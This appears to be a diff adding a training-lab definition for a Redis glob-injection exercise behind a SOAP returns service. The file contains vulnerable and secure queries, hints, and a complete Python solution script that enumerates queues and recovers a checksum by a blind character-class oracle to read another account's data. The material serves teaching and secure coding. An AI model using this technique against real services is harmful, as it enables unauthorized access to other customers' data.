@@ -1,0 +1,169 @@
+# SOAP-INS-03: Priority labels. Lab data for the NoSQLi Range academy.
+id: SOAP-INS-03
+order: 62
+title: Priority labels
+category: soap-api
+technique: engine
+api: soap
+api_entry: http://127.0.0.1:8680/soap/ReturnsService (WSDL /soap/ReturnsService?wsdl)
+difficulty: Insane
+engine: redis
+engine_version: Redis 8.2.11
+cwe:
+  primary: CWE-943
+  related:
+  - CWE-155
+  - CWE-204
+chain_techniques:
+- engine
+- blind
+summary: Return labels wait in Redis queues. ListLabelQueues places its pattern in a SCAN MATCH glob, so * lists the Key Accounts priority
+  queue; PeekLabel places the reprint checksum in a key pattern with only * removed, and a miss is a SOAP fault, so [..] classes recover
+  it.
+scenario: Carriers list their own label queue with ListLabelQueues and check a queued label against the reprint checksum printed on
+  it with PeekLabel. The reprint page charges reprints to the label's prepaid account. Key Accounts' priority labels are prepaid on
+  its account.
+objective: Reprint the first Key Accounts priority label and read its prepaid account.
+application:
+  feature: Returns service label queues (Redis) and the label reprint page
+  route: 'Start from the shop: finding the way in is part of the lab'
+  vulnerable_parameter: pattern (ListLabelQueues) and checksum (PeekLabel)
+  other_parameters:
+  - queue
+  - position
+  query_context: SCAN … MATCH <ns>:labelq:<pattern> and SCAN … MATCH <ns>:labelck:<queue>:<position>:<checksum> with * removed
+  start: /
+query:
+  vulnerable: |-
+    SCAN 0 MATCH nm2:soapins03:labelq:* COUNT 500
+    SCAN 0 MATCH nm2:soapins03:labelck:KAD-PRIORITY:01:[A-M]??????? COUNT 500
+  secure: |-
+    SCAN 0 MATCH nm2:soapins03:labelq:SWIFT:* COUNT 500   // your own queue only
+    EXISTS nm2:soapins03:labelck:SWIFT:01:AB23CD45
+learning_objectives:
+- Recognise Redis glob patterns behind a SOAP operation.
+- Use a fault/no-fault answer as a character-class oracle.
+- Finish the chain on a normal page.
+prerequisites:
+- RED-02 and SOAP-04 help.
+- curl. Python 3 with requests for the solution script (NM2_COOKIE="$C" python3 solve.py).
+accounts:
+- username: swiftship
+  password: Swiftship-2026
+  role: Carrier partner Swiftship Couriers (you; WS-Security UsernameToken)
+completion:
+  rule: target_documents_returned
+  condition: The reprint page showed the first Key Accounts priority label and its prepaid account.
+  evidence: The shop reports the label it reprinted; the validator compares it with the Key Accounts priority label.
+reset:
+  procedure: Rebuilds nm2_lab_soapins03 and deletes and reseeds this lab's Redis namespace with new ACL passwords with new reprint checksums
+    and prepaid accounts. Your progress is kept.
+  scope:
+  - mongodb
+  - redis
+secure_implementation:
+  reference: services/shop/src/features/soap-returns.js (region NM2:SOAP-INS-03 secure, labelQueues, checksumMatches)
+  summary: The pattern may only name the caller's own queue, and the checksum check asks for one exact key (EXISTS) of the documented
+    shape.
+code:
+  region: NM2:SOAP-INS-03
+  vulnerable: services/shop/src/vulnerable/soapins03-label-queues.js
+  secure: services/shop/src/features/soap-returns.js
+source_to_sink:
+- 'Way in: the WSDL''s ListLabelQueues says the pattern selects your queue; PeekLabel checks the reprint checksum and its answer links
+  the reprint page (/returns/labels/reprint).'
+- 'Step 1 (engine, SOAP): SCAN MATCH <ns>:labelq:<pattern>: * lists every queue, KAD-PRIORITY among them.'
+- 'Step 2 (blind, SOAP): SCAN MATCH <ns>:labelck:<queue>:<position>:<checksum without *>: a fault when nothing matches.'
+- 'Step 3 (page): POST /returns/labels/reprint with queue, position and checksum shows the prepaid account.'
+root_cause: Request text placed in Redis glob patterns with an incomplete escape; the queue was never checked against the caller.
+remediation:
+- Look up exact keys (EXISTS, HGET); never build SCAN or KEYS patterns from input.
+- Check that a queue belongs to the caller before reading it.
+- Keep codes out of key names.
+hints:
+- ListLabelQueues says the pattern selects your queue. What else could a pattern select?
+- PeekLabel removes one wildcard from the checksum. Redis has three.
+- '[A-M]??????? asks about the first character. Then reprint the label on /returns/labels/reprint.'
+solution:
+  walkthrough:
+  - text: 'Copy the Cookie header of any NexaMart2 request in the browser where you launched the lab into $C (it binds your requests
+      to this lab instance). Define the soap helper from SOAP-VH-01. Your own queue, then every queue:'
+    code: |-
+      soap() {  # soap <operation> <body XML> [user] [password]: one SOAP 1.1 call to the returns service
+        curl -s -H "Cookie: $C" -H 'Content-Type: text/xml; charset=utf-8' -H "SOAPAction: \"urn:nexamart2:returns:2021#$1\"" \
+          --data-binary "<soap:Envelope xmlns:soap=\"http://schemas.xmlsoap.org/soap/envelope/\"><soap:Header><wsse:Security xmlns:wsse=\"http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd\"><wsse:UsernameToken><wsse:Username>${3:-swiftship}</wsse:Username><wsse:Password>${4:-Swiftship-2026}</wsse:Password></wsse:UsernameToken></wsse:Security></soap:Header><soap:Body><$1 xmlns=\"urn:nexamart2:returns:2021\">$2</$1></soap:Body></soap:Envelope>" \
+          http://127.0.0.1:8680/soap/ReturnsService
+      }
+      soap ListLabelQueues '<pattern>SWIFT:*</pattern>'
+      soap ListLabelQueues '<pattern>*</pattern>'
+  - text: 'PeekLabel faults when nothing matches; classes and ? survive:'
+    code: soap PeekLabel '<queue>KAD-PRIORITY</queue><position>01</position><checksum>[A-M]???????</checksum>'
+  - text: 'Settle the eight characters with five questions each, then reprint the label on /returns/labels/reprint (a normal form).
+      The prepaid account is shown and the lab is solved; in the secure build the pattern * is refused. The complete solution script:'
+    code: |-
+      # SOAP-INS-03 solution (Python 3 with requests). NM2_COOKIE: the Cookie header of the browser where you launched the lab.
+      import os, re, sys, requests
+      from xml.sax.saxutils import escape
+
+      SHOP = os.environ.get("NM2_SHOP", "http://127.0.0.1:8680")
+      s = requests.Session()
+      for part in os.environ["NM2_COOKIE"].split(";"):  # keep the lab launch cookies, sign in afresh
+          name, _, value = part.strip().partition("=")
+          if name in ("nexamart2_lab", "nexamart2_build"):
+              s.cookies.set(name, value)
+
+      RS = "urn:nexamart2:returns:2021"
+      WSSE = "http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd"
+      A = sorted("ABCDEFGHJKLMNPQRSTUVWXYZ23456789")  # the code alphabet (no I, O, 0 or 1)
+
+
+      def soap(op, body, header=None, ns=RS, path="/soap/ReturnsService", v12=False, user="swiftship", password="Swiftship-2026"):
+          if header is None:
+              header = (f'<wsse:Security xmlns:wsse="{WSSE}"><wsse:UsernameToken><wsse:Username>{user}</wsse:Username>'
+                        f'<wsse:Password>{password}</wsse:Password></wsse:UsernameToken></wsse:Security>')
+          env = "http://www.w3.org/2003/05/soap-envelope" if v12 else "http://schemas.xmlsoap.org/soap/envelope/"
+          xml = (f'<soap:Envelope xmlns:soap="{env}"><soap:Header>{header}</soap:Header>'
+                 f'<soap:Body><{op} xmlns="{ns}">{body}</{op}></soap:Body></soap:Envelope>')
+          if v12:
+              headers = {"Content-Type": f'application/soap+xml; charset=utf-8; action="{ns}#{op}"'}
+          else:
+              headers = {"Content-Type": "text/xml; charset=utf-8", "SOAPAction": f'"{ns}#{op}"'}
+          return s.post(SHOP + path, data=xml.encode(), headers=headers)
+
+
+      def fault(r):
+          return "Fault>" in r.text
+
+
+      # 1. the queue pattern is a SCAN MATCH glob after the queue prefix: * lists every queue
+      r = soap("ListLabelQueues", "<pattern>*</pattern>")
+      labels = sorted(set(re.findall(r"<queue>([^<]+)</queue>\s*<position>([^<]+)</position>", r.text)))
+      kad = [x for x in labels if x[0] == "KAD-PRIORITY"]
+      print(labels)
+      if not kad:
+          sys.exit("the Key Accounts priority queue is not listed: " + r.text[:300])
+      queue, position = kad[0]
+
+
+      def peek(pattern):  # 2. the checksum is part of a key pattern: * is removed, [..] and ? are not; a miss is a fault
+          return not fault(soap("PeekLabel", f"<queue>{queue}</queue><position>{position}</position><checksum>{pattern}</checksum>"))
+
+
+      code = ""
+      for pos in range(8):
+          cands = A
+          while len(cands) > 1:
+              half = cands[: len(cands) // 2]
+              cands = half if peek(code + "[" + "".join(half) + "]" + "?" * (7 - pos)) else cands[len(cands) // 2:]
+          code += cands[0]
+      # 3. reprint the label with the recovered checksum (a normal form)
+      page = s.get(SHOP + "/returns/labels/reprint").text
+      csrf = re.search(r'name="csrf-token" content="([^"]+)"', page).group(1)
+      r = s.post(SHOP + "/returns/labels/reprint", data={"queue": queue, "position": position, "checksum": code, "_csrf": csrf})
+      acct = re.search(r'id="prepaid-account">([^<]+)<', r.text)
+      print(queue, position, code, r.status_code, acct.group(1) if acct else "-")
+      if not acct:
+          sys.exit("the reprint was refused")
+database_notes: In SCAN … MATCH, * matches any run of characters, ? exactly one and [..] one of a class. The reprint index keeps the
+  code in the key name, so a pattern on the name is a question about the code.
+regression_test: tests/e2e/test_labs.py::test_exploit[SOAP-INS-03-vulnerable]
